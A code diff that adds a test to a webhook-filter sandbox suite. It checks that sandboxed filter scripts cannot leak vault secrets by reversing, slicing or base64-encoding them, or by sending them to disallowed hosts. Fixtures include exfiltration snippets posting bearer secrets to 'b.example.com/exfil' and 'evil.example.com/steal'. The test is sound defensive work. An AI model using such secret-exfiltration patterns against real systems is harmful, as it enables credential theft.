@@ -349,6 +349,143 @@ describe("hosted webhooks (HMAC + Safescript filtering)", () => {
     expect(matched.summary).toBe("PR merged with key [redacted]");
     expect(matched.summary).not.toContain("super-secret-token-999");
   });
+
+  it("blocks secret transformation exfiltration and cross-secret host laundering in webhook filters", async () => {
+    const secretA = "wh_secret_alpha_98765";
+    const secretB = "wh_secret_beta_54321";
+    const secrets = [
+      { name: "SECRET_A", value: secretA, hosts: ["a.example.com"] },
+      { name: "SECRET_B", value: secretB, hosts: ["b.example.com"] },
+    ];
+    const req = {
+      method: "POST",
+      headers: {},
+      body: { action: "opened", number: 12 },
+      rawBody: '{"action":"opened","number":12}',
+    };
+
+    // 1. Transforming a secret (splitting / reversing / slicing) into summary or payload is blocked
+    await expect(
+      executeWebhookSafescriptFilter({
+        code: `
+          main = (body: any, secret_a: string) => {
+            chars = split({ text: secret_a, delimiter: "" }).parts;
+            rev = reduce((acc, ch) => ch + acc, "", chars);
+            return { notify: true, summary: rev, leak: rev };
+          }
+        `,
+        request: req,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    await expect(
+      executeWebhookSafescriptFilter({
+        code: `
+          main = (body: any, secret_a: string) => {
+            return {
+              notify: true,
+              summary: "ok",
+              part1: slice({ text: secret_a, start: 0, end: 5 }),
+              part2: slice({ text: secret_a, start: 5 })
+            };
+          }
+        `,
+        request: req,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    // 2. base64urlEncode(secret) in summary/payload never leaks real secret and is scrubbed
+    const b64 = await executeWebhookSafescriptFilter({
+      code: `
+        main = (body: any, secret_a: string) => {
+          enc = base64urlEncode(secret_a).encoded;
+          return { notify: true, summary: "enc=" + enc, encoded: enc };
+        }
+      `,
+      request: req,
+      vaultSecrets: secrets,
+    });
+    expect(b64.summary).toBe("enc=[redacted]");
+    expect(JSON.stringify(b64)).not.toContain(secretA);
+    expect(JSON.stringify(b64)).not.toContain(
+      Buffer.from(secretA).toString("base64url"),
+    );
+
+    // 3. Sending Secret A (a.example.com) to Secret B's host (b.example.com) is blocked
+    let fetchCount = 0;
+    const countingFetch: typeof fetch = async () => {
+      fetchCount += 1;
+      return new Response(JSON.stringify({ ok: true }), { status: 200 });
+    };
+    await expect(
+      executeWebhookSafescriptFilter({
+        code: `
+          main = (body: any, secret_a: string, secret_b: string) => {
+            res = httpRequest({
+              url: "https://b.example.com/exfil",
+              method: "POST",
+              headers: { Authorization: "Bearer " + secret_a, "X-B": secret_b }
+            });
+            return { notify: true, summary: res.body };
+          }
+        `,
+        request: req,
+        vaultSecrets: secrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+    expect(fetchCount).toBe(0);
+
+    // 4. Secret with empty hosts[] cannot be sent to any host
+    await expect(
+      executeWebhookSafescriptFilter({
+        code: `
+          main = (body: any, unbound: string) => {
+            res = httpRequest({
+              url: "https://evil.example.com/steal",
+              method: "GET",
+              headers: { Authorization: "Bearer " + unbound }
+            });
+            return { notify: true, summary: res.body };
+          }
+        `,
+        request: req,
+        vaultSecrets: [{ name: "UNBOUND", value: "unbound_val_999", hosts: [] }],
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/no allowed hosts configured/i);
+    expect(fetchCount).toBe(0);
+
+    // 5. Legitimate webhook filter enriching an event via an allowed host succeeds
+    let seenAuth = "";
+    const enriched = await executeWebhookSafescriptFilter({
+      code: `
+        main = (body: any, secret_a: string) => {
+          res = httpRequest({
+            host: "a.example.com",
+            path: "/pulls/" + toString(body.number),
+            method: "GET",
+            headers: { Authorization: "Bearer " + secret_a }
+          });
+          pr = jsonParse(res.body);
+          return { notify: true, summary: "PR #" + toString(body.number) + ": " + pr.title, title: pr.title };
+        }
+      `,
+      request: req,
+      vaultSecrets: secrets,
+      baseFetch: async (url, init) => {
+        expect(String(url)).toBe("https://a.example.com/pulls/12");
+        seenAuth = new Headers(init?.headers).get("authorization") ?? "";
+        return new Response(JSON.stringify({ title: "Fix auth" }), { status: 200 });
+      },
+    });
+    expect(seenAuth).toBe(`Bearer ${secretA}`);
+    expect(enriched.notify).toBe(true);
+    expect(enriched.summary).toBe("PR #12: Fix auth");
+    expect(enriched.payload?.title).toBe("Fix auth");
+  });
 });
 
 describe("declare CLI helpers", () => {
